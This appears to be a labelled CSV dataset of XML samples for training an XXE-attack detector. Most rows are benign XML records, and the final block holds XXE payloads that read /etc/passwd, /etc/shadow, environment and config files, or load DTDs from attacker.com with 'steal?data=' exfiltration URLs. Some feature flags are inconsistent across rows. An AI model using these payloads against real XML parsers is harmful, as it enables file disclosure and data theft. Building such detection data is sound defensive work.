@@ -1,0 +1,173 @@
+raw_xml,label,has_doctype,has_entity,has_system,has_external,has_parameter_entity,xml_length,entity_count,system_entity_count,has_external_ref
+"<?xml version=""1.0""?><note><to>Tove</to><from>Jani</from><heading>Reminder</heading><body>Don't forget me this weekend!</body></note>",0,0,0,0,0,0,133,0,0,0
+"<?xml version=""1.0"" encoding=""UTF-8""?><config><server><host>localhost</host><port>8080</port><timeout>30</timeout></server></config>",0,0,0,0,0,0,132,0,0,0
+"<?xml version=""1.0"" standalone=""yes""?><user><id>1001</id><name>Alice Smith</name><email>alice@example.com</email><role>admin</role></user>",0,0,0,0,0,0,138,0,0,0
+"<?xml version=""1.0""?><order><orderId>ORD-2024-0001</orderId><customerId>CUST-1234</customerId><items><item><sku>ITEM-001</sku><name>Laptop</name><quantity>1</quantity><price>999.99</price></item></items><total>999.99</total></order>",0,0,0,0,0,0,232,0,0,0
+"<?xml version=""1.0"" encoding=""ISO-8859-1""?><product><id>PROD-5678</id><name>Wireless Mouse</name><category>Electronics</category><attributes><color>Black</color><weight>0.2kg</weight></attributes><stock>150</stock></product>",0,0,0,0,0,0,224,0,0,0
+"<?xml version=""1.0""?><message><sender>support@example.com</sender><recipient>user@client.com</recipient><subject>Account Verification</subject><content>Please click the link to verify your account: https://example.com/verify?token=abc123</content><timestamp>2024-11-20T14:30:00Z</timestamp></message>",0,0,0,0,0,0,300,0,0,0
+"<?xml version=""1.0""?><weather><location><city>New York</city><country>USA</country></location><temperature>18°C</temperature><condition>Sunny</condition><humidity>60%</humidity><wind>10km/h</wind></weather>",0,0,0,0,0,0,206,0,0,0
+"<?xml version=""1.0""?><book><isbn>978-0134685991</isbn><title>Effective Java</title><author>Joshua Bloch</author><publisher>Addison-Wesley</publisher><year>2018</year><pages>416</pages></book>",0,0,0,0,0,0,191,0,0,0
+"<?xml version=""1.0"" encoding=""UTF-16""?><employee><id>EMP-789</id><name>Bob Johnson</name><department>Engineering</department><position>Software Engineer</position><hireDate>2022-01-15</hireDate><salary>85000</salary></employee>",0,0,0,0,0,0,227,0,0,0
+"<?xml version=""1.0""?><payment><transactionId>TRX-98765</transactionId><amount>249.99</amount><currency>USD</currency><method>Credit Card</method><status>Completed</status><cardLast4>4242</cardLast4></payment>",0,0,0,0,0,0,208,0,0,0
+"<?xml version=""1.0""?><log><level>INFO</level><source>Application</source><message>Server started successfully</message><timestamp>2024-11-20T09:00:00Z</timestamp></log>",0,0,0,0,0,0,168,0,0,0
+"<?xml version=""1.0""?><query><type>search</type><keywords>XML parsing</keywords><filters><category>Technical</category><dateRange>2024-01-01 to 2024-11-20</dateRange></filters><maxResults>10</maxResults></query>",0,0,0,0,0,0,210,0,0,0
+"<?xml version=""1.0""?><settings><theme>Dark</theme><notifications>true</notifications><language>English</language><fontSize>16px</fontSize></settings>",0,0,0,0,0,0,149,0,0,0
+"<?xml version=""1.0""?><feedback><userId>U-456</userId><rating>5</rating><comment>Great service!</comment><productId>PROD-5678</productId><submittedAt>2024-11-19T16:45:00Z</submittedAt></feedback>",0,0,0,0,0,0,194,0,0,0
+"<?xml version=""1.0""?><invoice><invoiceId>INV-2024-1234</invoiceId><issuer>Example Corp</issuer><recipient>Client Ltd</recipient><items><item><description>Web Development</description><quantity>10</quantity><unitPrice>150.00</unitPrice><total>1500.00</total></item></items><grandTotal>1500.00</grandTotal><dueDate>2024-12-20</dueDate></invoice>",0,0,0,0,0,0,343,0,0,0
+"<?xml version=""1.0""?><subscription><userId>U-789</userId><plan>Premium</plan><startDate>2024-06-01</startDate><endDate>2025-06-01</endDate><status>Active</status><features><feature>Unlimited Access</feature><feature>Priority Support</feature></features></subscription>",0,0,0,0,0,0,268,0,0,0
+"<?xml version=""1.0"" encoding=""UTF-8""?><menu><restaurant>Italian Bistro</restaurant><categories><category name=""Appetizers""><item><name>Bruschetta</name><price>8.99</price><description>Grilled bread with tomatoes and garlic</description></item></category><category name=""Main Courses""><item><name>Pasta Carbonara</name><price>18.99</price><description>Spaghetti with egg, cheese, pancetta</description></item></category></categories></menu>",0,0,0,0,0,0,439,0,0,0
+"<?xml version=""1.0""?><device><id>DEV-12345</id><type>Smartphone</type><brand>Samsung</brand><model>Galaxy S23</model><os>Android 14</os><storage>256GB</storage></device>",0,0,0,0,0,0,169,0,0,0
+"<?xml version=""1.0""?><event><id>EVT-6789</id><name>Tech Conference 2024</name><date>2024-12-05</date><location><venue>Convention Center</venue><city>San Francisco</city></location><attendees>500</attendees></event>",0,0,0,0,0,0,214,0,0,0
+"<?xml version=""1.0""?><backup><source>/home/user/docs</source><destination>/mnt/backup</destination><timestamp>2024-11-20T02:00:00Z</timestamp><status>Success</status><filesBackedUp>120</filesBackedUp></backup>",0,0,0,0,0,0,209,0,0,0
+"<?xml version=""1.0""?><contact><id>CONT-345</id><firstName>Emily</firstName><lastName>Davis</lastName><phone>+1-555-123-4567</phone><email>emily@example.com</email><address><street>123 Main St</street><city>Boston</city><zip>02108</zip></address></contact>",0,0,0,0,0,0,255,0,0,0
+"<?xml version=""1.0"" encoding=""ISO-8859-15""?><news><article><id>ART-789</id><title>XML Best Practices in 2024</title><author>Tech Writer</author><publishDate>2024-11-18</publishDate><content>Learn how to write secure and efficient XML documents...</content><tags><tag>XML</tag><tag>Security</tag></tags></article></news>",0,0,0,0,0,0,319,0,0,0
+"<?xml version=""1.0""?><quiz><id>QUIZ-101</id><title>Programming Fundamentals</title><questions><question><id>Q1</id><text>What is XML used for?</text><options><option>A) Styling web pages</option><option>B) Storing and transporting data</option></options><correctAnswer>B</correctAnswer></question></questions></quiz>",0,0,0,0,0,0,316,0,0,0
+"<?xml version=""1.0""?><game><id>GAME-2024</id><name>Adventure Quest</name><genre>Role-Playing</genre><platform>PC</platform><releaseDate>2024-10-01</releaseDate><rating>4.5/5</rating></game>",0,0,0,0,0,0,189,0,0,0
+"<?xml version=""1.0""?><billing><customerId>CUST-789</customerId><cycle>Monthly</cycle><amount>49.99</amount><dueDate>2024-11-30</dueDate><paymentMethod>Direct Debit</paymentMethod></billing>",0,0,0,0,0,0,189,0,0,0
+"<?xml version=""1.0""?><calendar><event><title>Team Meeting</title><date>2024-11-21</date><time>10:00 AM</time><location>Conference Room A</location><attendees><attendee>Alice</attendee><attendee>Bob</attendee></attendees></event></calendar>",0,0,0,0,0,0,239,0,0,0
+"<?xml version=""1.0"" encoding=""UTF-8""?><apiRequest><endpoint>/api/users</endpoint><method>GET</method><headers><header name=""Authorization"">Bearer abc123xyz</header><header name=""Content-Type"">application/xml</header></headers><params><param name=""page"">1</param><param name=""limit"">20</param></params></apiRequest>",0,0,0,0,0,0,314,0,0,0
+"<?xml version=""1.0""?><productReview><productId>PROD-123</productId><reviewerName>John Doe</reviewerName><rating>4</rating><reviewText>Good product, works as expected</reviewText><date>2024-11-17</date></productReview>",0,0,0,0,0,0,217,0,0,0
+"<?xml version=""1.0""?><network><interface>eth0</interface><ipAddress>192.168.1.100</ipAddress><subnetMask>255.255.255.0</subnetMask><gateway>192.168.1.1</gateway><dns>8.8.8.8</dns></network>",0,0,0,0,0,0,189,0,0,0
+"<?xml version=""1.0""?><task><id>TASK-456</id><title>Fix Login Bug</title><assignee>Bob</assignee><status>In Progress</status><priority>High</priority><dueDate>2024-11-25</dueDate></task>",0,0,0,0,0,0,185,0,0,0
+"<?xml version=""1.0""?><music><song><id>SONG-789</id><title>Hello World</title><artist>Tech Band</artist><album>Code Vibes</album><year>2024</year><duration>3:45</duration></song></music>",0,0,0,0,0,0,185,0,0,0
+"<?xml version=""1.0"" encoding=""UTF-16""?><video><id>VID-123</id><title>XML Tutorial</title><creator>Tech Instructor</creator><duration>15:30</duration><format>MP4</format><size>250MB</size></video>",0,0,0,0,0,0,195,0,0,0
+"<?xml version=""1.0""?><survey><id>SURV-456</id><title>Customer Satisfaction</title><questions><question><text>How satisfied are you with our service?</text><type>Rating</type><options>1-5</options></question></questions></survey>",0,0,0,0,0,0,228,0,0,0
+"<?xml version=""1.0""?><printer><id>PRN-789</id><model>HP LaserJet</model><status>Online</status><jobs><job><id>JOB-101</id><document>Report.pdf</document><pages>10</pages><status>Printing</status></job></jobs></printer>",0,0,0,0,0,0,218,0,0,0
+"<?xml version=""1.0""?><bank><account><number>1234567890</number><type>Savings</type><balance>5000.00</balance><currency>USD</currency><holder>Alice Smith</holder></account></bank>",0,0,0,0,0,0,178,0,0,0
+"<?xml version=""1.0"" encoding=""ISO-8859-1""?><translation><sourceLang>English</sourceLang><targetLang>Spanish</targetLang><text>Hello, how are you?</text><translation>Hola, ¿cómo estás?</translation></translation>",0,0,0,0,0,0,211,0,0,0
+"<?xml version=""1.0""?><fitness><workout><id>WO-123</id><type>Running</type><duration>30min</duration><distance>5km</distance><calories>300</calories><date>2024-11-19</date></workout>",0,0,0,0,0,0,181,0,0,0
+"<?xml version=""1.0""?><email><from>john@example.com</from><to>jane@example.com</to><subject>Meeting Agenda</subject><body>Attached is the agenda for tomorrow's meeting.</body><attachments><attachment>agenda.pdf</attachment></attachments></email>",0,0,0,0,0,0,244,0,0,0
+"<?xml version=""1.0""?><inventory><item><sku>INV-001</sku><name>Office Chair</name><quantity>25</quantity><reorderLevel>10</reorderLevel><location>Warehouse A</location></item></inventory>",0,0,0,0,0,0,186,0,0,0
+"<?xml version=""1.0""?><travel><booking><id>BOOK-789</id><type>Flight</type><origin>LA</origin><destination>NY</destination><date>2024-12-10</date><passenger>Alice Smith</passenger><seat>B12</seat></booking>",0,0,0,0,0,0,205,0,0,0
+"<?xml version=""1.0"" encoding=""UTF-8""?><cms><page><id>PAGE-123</id><title>Homepage</title><content><h1>Welcome to Our Website</h1><p>Learn more about our services.</p></content><published>true</published></page>",0,0,0,0,0,0,210,0,0,0
+"<?xml version=""1.0""?><monitor><system>Server-01</system><cpuUsage>45%</cpuUsage><memoryUsage>60%</memoryUsage><diskUsage>75%</diskUsage><temperature>40°C</temperature></monitor>",0,0,0,0,0,0,177,0,0,0
+"<?xml version=""1.0""?><recipe><id>REC-456</id><name>Chocolate Cake</name><ingredients><ingredient><name>Flour</name><amount>2 cups</amount></ingredient><ingredient><name>Sugar</name><amount>1.5 cups</amount></ingredient></ingredients><steps><step>Mix ingredients</step><step>Bake at 350°F for 30min</step></steps></recipe>",0,0,0,0,0,0,321,0,0,0
+"<?xml version=""1.0""?><subscription><userId>U-101</userId><plan>Basic</plan><status>Active</status><renewalDate>2025-01-15</renewalDate></subscription>",0,0,0,0,0,0,150,0,0,0
+"<?xml version=""1.0"" encoding=""ISO-8859-15""?><language><code>en</code><name>English</name><country>USA</country><characters>26</characters></language>",0,0,0,0,0,0,149,0,0,0
+"<?xml version=""1.0""?><app><id>APP-789</id><name>Weather App</name><version>2.1.0</version><developer>Weather Inc</developer><platform>iOS</platform><downloads>1000000</downloads></app>",0,0,0,0,0,0,184,0,0,0
+"<?xml version=""1.0""?><ticket><id>TKT-123</id><type>Support</type><subject>Login Issue</subject><status>Open</status><reporter>user@example.com</reporter><assignedTo>support@example.com</assignedTo></ticket>",0,0,0,0,0,0,206,0,0,0
+"<?xml version=""1.0""?><surveyResponse><surveyId>SURV-456</surveyId><userId>U-789</userId><responses><question id=""Q1"">5</question><question id=""Q2"">Very Satisfied</question></responses></surveyResponse>",0,0,0,0,0,0,201,0,0,0
+"<?xml version=""1.0"" encoding=""UTF-8""?><feed><title>Tech News</title><link>https://example.com/tech-feed</link><entries><entry><title>New XML Parser Released</title><link>https://example.com/news/parser</link><pubDate>2024-11-15</pubDate></entry></entries></feed>",0,0,0,0,0,0,262,0,0,0
+"<?xml version=""1.0""?><car><id>CAR-456</id><make>Toyota</make><model>Camry</model><year>2024</year><color>White</color><mileage>5000</mileage></car>",0,0,0,0,0,0,147,0,0,0
+"<?xml version=""1.0""?><education><course><id>COURSE-789</id><title>XML Programming</title><instructor>Dr. Lee</instructor><duration>8 weeks</duration><level>Intermediate</level></course>",0,0,0,0,0,0,185,0,0,0
+"<?xml version=""1.0""?><insurance><policy><id>POL-123</id><type>Health</type><holder>Bob Johnson</holder><coverage>Medical, Dental</coverage><premium>200.00</premium><expiryDate>2025-11-20</expiryDate></policy>",0,0,0,0,0,0,208,0,0,0
+"<?xml version=""1.0"" encoding=""UTF-16""?><message><type>Notification</type><content>Your order has been shipped!</content><userId>U-456</userId><timestamp>2024-11-20T16:00:00Z</timestamp></message>",0,0,0,0,0,0,195,0,0,0
+"<?xml version=""1.0""?><library><book><id>LIB-789</id><title>XML Security Guide</title><author>Jane Smith</author><genre>Technical</genre><available>true</available></book></library>",0,0,0,0,0,0,180,0,0,0
+"<?xml version=""1.0""?><paymentRequest><amount>199.99</amount><currency>EUR</currency><merchantId>MERCH-789</merchantId><description>Subscription Renewal</description></paymentRequest>",0,0,0,0,0,0,182,0,0,0
+"<?xml version=""1.0""?><log><level>ERROR</level><source>Database</source><message>Connection failed: Timeout</message><timestamp>2024-11-20T10:15:00Z</timestamp></log>",0,0,0,0,0,0,165,0,0,0
+"<?xml version=""1.0"" encoding=""ISO-8859-1""?><product><id>PROD-901</id><name>Wireless Headphones</name><price>149.99</price><brand>AudioTech</brand><warranty>1 year</warranty></product>",0,0,0,0,0,0,183,0,0,0
+"<?xml version=""1.0""?><userProfile><userId>U-234</userId><firstName>Michael</firstName><lastName>Brown</lastName><age>35</age><preferences><notifications>false</notifications><theme>Light</theme></preferences></userProfile>",0,0,0,0,0,0,222,0,0,0
+"<?xml version=""1.0""?><orderStatus><orderId>ORD-2024-0002</orderId><status>Shipped</status><trackingNumber>TRACK-12345</trackingNumber><estimatedDelivery>2024-11-23</estimatedDelivery></orderStatus>",0,0,0,0,0,0,197,0,0,0
+"<?xml version=""1.0"" encoding=""UTF-8""?><apiResponse><status>200</status><message>Success</message><data><userId>U-567</userId><username>mike123</username></data></apiResponse>",0,0,0,0,0,0,174,0,0,0
+"<?xml version=""1.0""?><weatherAlert><location>London</location><type>Rain</type><severity>Moderate</severity><startTime>2024-11-21T08:00:00Z</startTime><endTime>2024-11-21T18:00:00Z</endTime></weatherAlert>",0,0,0,0,0,0,205,0,0,0
+"<?xml version=""1.0""?><bookReview><isbn>978-1491901850</isbn><title>Python Crash Course</title><reviewer>Tech Reader</reviewer><rating>5</rating><comment>Excellent for beginners</comment></bookReview>",0,0,0,0,0,0,199,0,0,0
+"<?xml version=""1.0""?><employeeDetails><id>EMP-345</id><name>Sarah Wilson</name><department>Marketing</department><position>Marketing Manager</position><skills><skill>Digital Marketing</skill><skill>SEO</skill></skills></employeeDetails>",0,0,0,0,0,0,236,0,0,0
+"<?xml version=""1.0"" encoding=""UTF-16""?><backupStatus><id>BACK-789</id><source>/var/www</source><destination>s3://backup-bucket</destination><status>Failed</status><error>Insufficient storage</error></backupStatus>",0,0,0,0,0,0,213,0,0,0
+"<?xml version=""1.0""?><contactForm><name>David Clark</name><email>david@example.com</email><subject>Product Inquiry</subject><message>Can you provide more details about PROD-5678?</message></contactForm>",0,0,0,0,0,0,202,0,0,0
+"<?xml version=""1.0""?><newsArticle><title>Cybersecurity Trends 2024</title><author>Security Expert</author><publishDate>2024-11-16</publishDate><content>XXE attacks remain a top threat to XML-based applications...</content></newsArticle>",0,0,0,0,0,0,236,0,0,0
+"<?xml version=""1.0"" encoding=""ISO-8859-15""?><quizResult><quizId>QUIZ-101</quizId><userId>U-890</userId><score>80%</score><passed>true</passed><completedAt>2024-11-20T11:30:00Z</completedAt></quizResult>",0,0,0,0,0,0,202,0,0,0
+"<?xml version=""1.0""?><gameScore><gameId>GAME-2024</gameId><userId>U-345</userId><score>1500</score><rank>5</rank><playedAt>2024-11-19T20:00:00Z</playedAt></gameScore>",0,0,0,0,0,0,166,0,0,0
+"<?xml version=""1.0""?><billingStatement><customerId>CUST-456</customerId><period>November 2024</period><totalAmount>129.99</totalAmount><transactions><transaction><date>2024-11-05</date><description>Subscription</description><amount>49.99</amount></transaction></transactions></billingStatement>",0,0,0,0,0,0,294,0,0,0
+"<?xml version=""1.0"" encoding=""UTF-8""?><calendarEvent><title>Project Deadline</title><date>2024-12-01</date><time>5:00 PM</time><priority>Urgent</priority><reminder>24h</reminder></calendarEvent>",0,0,0,0,0,0,194,0,0,0
+"<?xml version=""1.0""?><networkStatus><interface>wifi0</interface><status>Connected</status><signalStrength>90%</signalStrength><ssid>HomeWiFi</ssid></networkStatus>",0,0,0,0,0,0,163,0,0,0
+"<?xml version=""1.0""?><taskUpdate><taskId>TASK-456</taskId><status>Completed</status><completedAt>2024-11-22T15:00:00Z</completedAt><comments>Bug fixed successfully</comments></taskUpdate>",0,0,0,0,0,0,187,0,0,0
+"<?xml version=""1.0""?><musicPlaylist><id>PL-789</id><name>Workout Mix</name><songs><songId>SONG-123</songId><songId>SONG-456</songId></songs><owner>U-123</owner></musicPlaylist>",0,0,0,0,0,0,176,0,0,0
+"<?xml version=""1.0"" encoding=""UTF-16""?><videoMetadata><id>VID-456</id><title>Security Best Practices</title><category>Cybersecurity</category><tags><tag>XXE</tag><tag>XML</tag></tags><views>5000</views></videoMetadata>",0,0,0,0,0,0,218,0,0,0
+"<?xml version=""1.0""?><surveyQuestion><id>Q-789</id><text>Would you recommend our product to others?</text><type>Yes/No</type></surveyQuestion>",0,0,0,0,0,0,142,0,0,0
+"<?xml version=""1.0""?><printerJob><id>JOB-102</id><document>Invoice.pdf</document><pages>5</pages><status>Completed</status><printedAt>2024-11-20T13:00:00Z</printedAt></printerJob>",0,0,0,0,0,0,179,0,0,0
+"<?xml version=""1.0"" encoding=""ISO-8859-1""?><bankTransaction><accountNumber>1234567890</accountNumber><type>Deposit</type><amount>1000.00</amount><date>2024-11-18</date><description>Salary</description></bankTransaction>",0,0,0,0,0,0,219,0,0,0
+"<?xml version=""1.0""?><fitnessLog><userId>U-678</userId><date>2024-11-20</date><activities><activity><type>Yoga</type><duration>45min</duration><calories>200</calories></activity></activities></fitnessLog>",0,0,0,0,0,0,204,0,0,0
+"<?xml version=""1.0""?><emailTemplate><id>TMPL-123</id><name>Welcome Email</name><subject>Welcome to Our Service!</subject><body>Dear {{name}}, Thank you for signing up. Your account is now active.</body></emailTemplate>",0,0,0,0,0,0,218,0,0,0
+"<?xml version=""1.0"" encoding=""UTF-8""?><inventoryUpdate><sku>INV-001</sku><quantity>20</quantity><lastUpdated>2024-11-20T12:00:00Z</lastUpdated></inventoryUpdate>",0,0,0,0,0,0,161,0,0,0
+"<?xml version=""1.0""?><travelBooking><id>BOOK-456</id><type>Hotel</type><hotelName>City Hotel</hotelName><checkIn>2024-12-05</checkIn><checkOut>2024-12-08</checkOut><guests>2</guests></travelBooking>",0,0,0,0,0,0,198,0,0,0
+"<?xml version=""1.0""?><cmsPageUpdate><pageId>PAGE-123</pageId><content><h1>Welcome to Our Updated Website</h1><p>Check out our new features!</p></content><updatedAt>2024-11-20T10:00:00Z</updatedAt></cmsPageUpdate>",0,0,0,0,0,0,212,0,0,0
+"<?xml version=""1.0""?><!DOCTYPE foo [<!ENTITY xxe SYSTEM ""file:///etc/passwd"">]><data>&xxe;</data>",1,1,1,1,0,0,97,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY xxe PUBLIC ""-//TEST//"" ""http://attacker.com/evil.dtd"">]><root>&xxe;</root>",1,1,1,0,0,0,120,1,0,0
+"<?xml version=""1.0"" encoding=""UTF-8""?><!DOCTYPE doc [<!ENTITY xxe SYSTEM ""file:///c:/windows/win.ini"">]><config>&xxe;</config>",1,1,1,1,0,0,126,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM ""http://attacker.com/malicious.dtd"">%xxe;]><data>&internal;</data>",1,1,1,1,0,1,124,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY xxe SYSTEM ""file:///proc/self/environ"">]><request>&xxe;</request>",1,1,1,1,0,0,111,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE doc [<!ENTITY % a SYSTEM ""http://attacker.com/param.dtd"">%a;%b;]><body>&c;</body>",1,1,1,1,0,1,112,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE foo [<!ENTITY xxe SYSTEM ""ftp://attacker.com/steal.txt"">]><payload>&xxe;</payload>",1,1,1,1,0,0,113,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY xxe SYSTEM ""php://filter/read=convert.base64-encode/resource=/etc/passwd"">]><data>&xxe;</data>",1,1,1,1,0,0,140,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY % dtd SYSTEM ""http://attacker.com/nested.dtd""><!ENTITY xxe SYSTEM ""file:///var/log/auth.log"">]><log>&xxe;</log>",1,1,1,1,0,1,157,2,2,1
+"<?xml version=""1.0"" encoding=""ISO-8859-1""?><!DOCTYPE doc [<!ENTITY xxe PUBLIC ""-//W3C//DTD XHTML 1.0 Strict//EN"" ""http://attacker.com/evil.dtd"">]><html>&xxe;</html>",1,1,1,0,0,0,164,1,0,0
+"<?xml version=""1.0""?><!DOCTYPE foo [<!ENTITY xxe SYSTEM ""file:///etc/shadow"">]><user>&xxe;</user>",1,1,1,1,0,0,97,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY % xxe SYSTEM ""http://attacker.com/steal.dtd"">%xxe;]><response>&exfiltrate;</response>",1,1,1,1,0,1,131,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY xxe SYSTEM ""file:///c:/boot.ini"">]><config>&xxe;</config>",1,1,1,1,0,0,103,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE doc [<!ENTITY % a ""<!ENTITY b SYSTEM 'file:///etc/passwd'>"">%a;]><data>&b;</data>",1,1,1,1,0,1,112,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE foo [<!ENTITY xxe SYSTEM ""http://attacker.com:8080/steal?data=%file%"">]><payload>&xxe;</payload>",1,1,1,1,0,0,127,1,1,1
+"<?xml version=""1.0"" encoding=""UTF-16""?><!DOCTYPE test [<!ENTITY xxe SYSTEM ""php://input"">]><request>&xxe;</request>",1,1,1,1,0,0,115,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY xxe SYSTEM ""file:///proc/cpuinfo"">]><system>&xxe;</system>",1,1,1,1,0,0,104,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE doc [<!ENTITY % dtd ""http://attacker.com/blind.dtd"">%dtd;%exfiltrate;]><body>test</body>",1,1,1,0,0,1,119,1,0,0
+"<?xml version=""1.0""?><!DOCTYPE foo [<!ENTITY xxe PUBLIC ""-//ATTACK//"" ""file:///etc/hosts"">]><data>&xxe;</data>",1,1,1,0,0,0,110,1,0,0
+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY xxe SYSTEM ""http://attacker.com/evil.dtd""><!ENTITY yye SYSTEM ""file:///etc/passwd"">]><root>&xxe;&yye;</root>",1,1,1,1,0,0,154,2,2,1
+"<?xml version=""1.0"" encoding=""UTF-8""?><!DOCTYPE doc [<!ENTITY xxe SYSTEM ""file:///var/www/html/config.php"">]><config>&xxe;</config>",1,1,1,1,0,0,131,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY % xxe SYSTEM ""http://attacker.com/param2.dtd"">%xxe;%b;%c;]><response>&d;</response>",1,1,1,1,0,1,129,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE foo [<!ENTITY xxe SYSTEM ""file:///c:/users/public/documents/test.txt"">]><payload>&xxe;</payload>",1,1,1,1,0,0,127,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY xxe SYSTEM ""php://filter/convert.base64-encode/resource=/var/www/db.php"">]><data>&xxe;</data>",1,1,1,1,0,0,139,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE doc [<!ENTITY % a SYSTEM ""http://attacker.com/dtd1.dtd"">%a;<!ENTITY % b SYSTEM ""http://attacker.com/dtd2.dtd"">%b;]><body>&final;</body>",1,1,1,1,0,1,166,2,2,1
+"<?xml version=""1.0"" encoding=""ISO-8859-15""?><!DOCTYPE root [<!ENTITY xxe SYSTEM ""file:///etc/resolv.conf"">]><network>&xxe;</network>",1,1,1,1,0,0,132,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE foo [<!ENTITY xxe PUBLIC ""-//W3C//DTD XML 1.0//EN"" ""http://attacker.com/malicious.dtd"">]><xml>&xxe;</xml>",1,1,1,0,0,0,136,1,0,0
+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY xxe SYSTEM ""http://attacker.com:443/steal?data=%file%"">]><request>&xxe;</request>",1,1,1,1,0,0,127,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE doc [<!ENTITY xxe SYSTEM ""file:///proc/meminfo"">]><system>&xxe;</system>",1,1,1,1,0,0,103,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY % dtd SYSTEM ""http://attacker.com/blind2.dtd"">%dtd;%exfil;]><body>blind</body>",1,1,1,1,0,1,124,1,1,1
+"<?xml version=""1.0"" encoding=""UTF-8""?><!DOCTYPE foo [<!ENTITY xxe SYSTEM ""file:///etc/apache2/apache2.conf"">]><server>&xxe;</server>",1,1,1,1,0,0,132,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY % xxe ""<!ENTITY yye SYSTEM 'file:///etc/passwd'>"">%xxe;]><data>&yye;</data>",1,1,1,1,0,1,121,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE doc [<!ENTITY xxe SYSTEM ""ftp://attacker.com:21/evil.txt"">]><payload>&xxe;</payload>",1,1,1,1,0,0,115,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY xxe SYSTEM ""php://filter/read=string.strip_tags/resource=/etc/passwd"">]><data>&xxe;</data>",1,1,1,1,0,0,136,1,1,1
+"<?xml version=""1.0"" encoding=""UTF-16""?><!DOCTYPE foo [<!ENTITY xxe SYSTEM ""file:///c:/windows/system32/drivers/etc/hosts"">]><config>&xxe;</config>",1,1,1,1,0,0,146,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY xxe PUBLIC ""-//ATTACK//DTD EVIL//EN"" ""http://attacker.com/evil.dtd"">]><root>&xxe;</root>",1,1,1,0,0,0,134,1,0,0
+"<?xml version=""1.0""?><!DOCTYPE doc [<!ENTITY % a SYSTEM ""http://attacker.com/param3.dtd"">%a;%b;%c;%d;]><response>&e;</response>",1,1,1,1,0,1,127,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY xxe SYSTEM ""file:///var/log/syslog"">]><log>&xxe;</log>",1,1,1,1,0,0,100,1,1,1
+"<?xml version=""1.0"" encoding=""ISO-8859-1""?><!DOCTYPE foo [<!ENTITY xxe SYSTEM ""http://attacker.com/steal.dtd""><!ENTITY yye SYSTEM ""file:///etc/shadow"">]><data>&xxe;&yye;</data>",1,1,1,1,0,0,176,2,2,1
+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY xxe SYSTEM ""php://filter/convert.base64-encode/resource=/c:/xampp/htdocs/config.php"">]><config>&xxe;</config>",1,1,1,1,0,0,155,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE doc [<!ENTITY % dtd SYSTEM ""http://attacker.com/nested2.dtd"">%dtd;<!ENTITY xxe SYSTEM ""file:///proc/self/cmdline"">]><system>&xxe;</system>",1,1,1,1,0,1,169,2,2,1
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY xxe PUBLIC ""-//W3C//DTD HTML 4.01//EN"" ""http://attacker.com/malicious.dtd"">]><html>&xxe;</html>",1,1,1,0,0,0,141,1,0,0
+"<?xml version=""1.0"" encoding=""UTF-8""?><!DOCTYPE foo [<!ENTITY xxe SYSTEM ""file:///etc/mysql/my.cnf"">]><db>&xxe;</db>",1,1,1,1,0,0,116,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY % xxe SYSTEM ""http://attacker.com/param4.dtd"">%xxe;]><response>&secret;</response>",1,1,1,1,0,1,128,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE doc [<!ENTITY xxe SYSTEM ""file:///c:/program files/apache/conf/httpd.conf"">]><server>&xxe;</server>",1,1,1,1,0,0,130,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY xxe SYSTEM ""http://attacker.com:8000/steal?data=%file%"">]><payload>&xxe;</payload>",1,1,1,1,0,0,128,1,1,1
+"<?xml version=""1.0"" encoding=""UTF-16""?><!DOCTYPE foo [<!ENTITY xxe SYSTEM ""php://filter/read=convert.base64-encode/resource=/var/log/apache2/access.log"">]><log>&xxe;</log>",1,1,1,1,0,0,171,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE test [<!ENTITY xxe SYSTEM ""file:///proc/version"">]><system>&xxe;</system>",1,1,1,1,0,0,104,1,1,1
+"<?xml version=""1.0""?><!DOCTYPE doc [<!ENTITY % a ""<!ENTITY b SYSTEM 'http://attacker.com/steal.dtd'>"">%a;<!ENTITY c SYSTEM 'file:///etc/passwd'>]><data>&b;&c;</data>",1,1,1,1,0,1,165,2,2,1
+"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY xxe PUBLIC ""-//ATTACK//DTD STEAL//EN"" ""file:///var/www/html/db_config.php"">]><config>&xxe;</config>",1,1,1,0,0,0,145,1,0,0
+"<?xml version=""1.0"" encoding=""ISO-8859-15""?><!DOCTYPE foo [<!ENTITY xxe SYSTEM ""http://attacker.com/evil2.dtd""><!ENTITY yye SYSTEM ""file:///etc/resolv.conf"">]><data>&xxe;&yye;</data>",1,1,1,1,0,0,182,2,2,1
